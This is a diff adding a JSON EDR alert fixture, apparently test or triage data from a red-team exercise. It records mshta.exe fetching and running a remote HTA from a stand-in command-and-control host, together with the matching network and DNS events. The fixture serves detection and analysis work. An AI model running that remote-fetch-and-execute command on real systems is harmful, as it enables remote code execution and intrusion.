@@ -1,0 +1,47 @@
+{
+ "alert_id": "FRESH-03",
+ "title": "mshta executed a remote HTA",
+ "source": "EDR",
+ "host": "WS-RT-02",
+ "description": "mshta.exe fetched and ran an HTA over HTTPS.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\redteam-op2"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:14Z",
+   "pid": 4400,
+   "ppid": 2000,
+   "image": "C:\\Windows\\System32\\mshta.exe",
+   "command_line": "mshta.exe https://redteam-c2.example/op/stage.hta",
+   "user": "CORP\\redteam-op2"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:00:15Z",
+   "pid": 4400,
+   "src_ip": "10.20.1.25",
+   "dst_ip": "198.51.100.240",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 600,
+   "bytes_in": 22000,
+   "domain": "redteam-c2.example"
+  }
+ ],
+ "dns_queries": [
+  {
+   "timestamp": "2026-11-10T14:00:14Z",
+   "query": "redteam-c2.example",
+   "response_ips": [
+    "198.51.100.240"
+   ]
+  }
+ ]
+}
